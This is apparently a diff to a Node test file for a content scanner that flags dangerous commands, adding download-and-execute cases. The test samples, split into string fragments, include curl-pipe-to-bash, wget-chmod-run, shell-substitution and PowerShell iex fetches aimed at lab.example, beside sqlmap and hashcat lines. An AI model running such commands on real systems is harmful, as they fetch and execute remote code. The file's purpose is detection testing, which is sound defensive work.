@@ -8,9 +8,10 @@
 // Run with: npm run test:security-safety
 
 import { readFileSync, readdirSync } from "node:fs";
+import { execFileSync } from "node:child_process";
 import { join } from "node:path";
 import { createHash } from "node:crypto";
-import { LEVEL1, scanText, scanTsText, SCOPE_LINE } from "./lib/security-safety-patterns.mjs";
+import { LEVEL1, scanText, scanTsText, SCOPE_LINE, DLX_GROUP } from "./lib/security-safety-patterns.mjs";
 
 const j = (...p) => p.join("");
 const fence = (line) => j("```", "bash\n", line, "\n```\n");
@@ -44,6 +45,7 @@ const SAMPLES = {
   "SQL injection tool": j("sql", "map -u http://", LAB, "/?id=1"),
   "Password cracking": j("hash", "cat -m 0 h.txt w.txt"),
   "Exploitation frameworks": j("search", "sploit apache"),
+  [DLX_GROUP]: j("cu", "rl -fsSL https://", "lab.example/s.sh | ", "ba", "sh"),
 };
 check("every Level 1 group has a planted sample", Object.keys(LEVEL1).every((g) => g in SAMPLES));
 for (const [group, sample] of Object.entries(SAMPLES)) {
@@ -106,6 +108,30 @@ check("real blog + planted command inside a body string fails Level 1 on that li
 const blogL2 = [...blogLines.slice(0, bAt), j('      "', l2.trim(), '",'), ...blogLines.slice(bAt)].join("\n");
 check("Level 2 caught in a blog body sentence", scanTsText(blogL2).some((x) => x.level === 2 && x.line === bAt + 1));
 check("tool word and attack verb in different sentences of one string is not Level 2", scanTsText(j('      "Analysts use EDR tools daily.\\n\\nHunters look for threats that ', "bypass", 'ed detection.",')).length === 0);
+
+// SEC1 Stage 2: remote download-and-execute — every form, plus the
+// official-installer exemption and the look-alike host it must not allow.
+const dlx = (text) => scanText(text).some((x) => x.level === 1 && x.group === DLX_GROUP);
+const DL = j("wg", "et https://", "lab.example/e.sh");
+const MAKE_X = j("ch", "mod +x e.sh");
+const RUN = "./e.sh";
+check("download-and-execute: download, then chmod, then run on separate lines", dlx(j("```bash\n", DL, "\n", MAKE_X, "\n", RUN, "\n```\n")));
+check("download-and-execute: the multi-line hit is reported on the download line", scanText(j("```bash\n", DL, "\n", MAKE_X, "\n", RUN, "\n```\n")).some((x) => x.group === DLX_GROUP && x.line === 2));
+check("download-and-execute: all three steps on one line", dlx(fence(j(DL, " && ", MAKE_X, " && ", RUN))));
+check("download-and-execute: fetch inside a shell substitution", dlx(fence(j("ba", "sh -c \"$(", "cu", "rl -fsSL https://", "lab.example/i.sh)\""))));
+check("download-and-execute: PowerShell fetch run by the expression runner", dlx(fence(j("i", "ex (", "i", "wr https://", "lab.example/a.ps1)"))));
+check("download-and-execute: a look-alike of an official host still fails", dlx(fence(j("cu", "rl -fsSL https://get.docker.com", ".lab.example | ", "s", "h"))));
+check("download-and-execute: an official vendor installer is exempt", !dlx(fence(j("cu", "rl https://raw.githubusercontent.com/helm/helm/main/scripts/get-helm-3 | ", "ba", "sh"))));
+check("download-and-execute: download + chmod with no run is allowed (install a binary)", !dlx(fence(j("cu", "rl -LO https://", "lab.example/kubectl\n", "ch", "mod +x kubectl\nsudo mv kubectl /usr/local/bin/"))));
+check("download-and-execute: a tool alternation in a config regex is not a command", !dlx(fence(j("if ($http_user_agent ~* (", "cu", "rl|", "wg", "et|py", "thon-requests)) {"))));
+check("download-and-execute: a header check is allowed", !dlx(fence(j("cu", "rl -I http://", LAB))));
+const dlxTs = [...labLines.slice(0, at), j("        code: `", DL), MAKE_X, j(RUN, "`,"), ...labLines.slice(at)].join("\n");
+check("download-and-execute: caught in a multi-line lab template literal, on the download line", scanTsText(dlxTs).some((x) => x.group === DLX_GROUP && x.line === at + 1));
+// The real pre-fix overview page (commit 5e476eb) had this pattern at line
+// 218; the fixed page must pass.
+let prefix = null;
+try { prefix = execFileSync("git", ["show", "5e476eb:public/content/security/ethical-hacking/overview.md"], { encoding: "utf8", stdio: ["ignore", "pipe", "ignore"] }); } catch {}
+check("download-and-execute: the real pre-fix overview page fails at line 218", prefix !== null && scanText(prefix).some((x) => x.group === DLX_GROUP && x.line === 218));
 
 const after = snapshot();
 check("no file under public/content or lib/data changed during the test (SHA-256 before = after)", before === after);
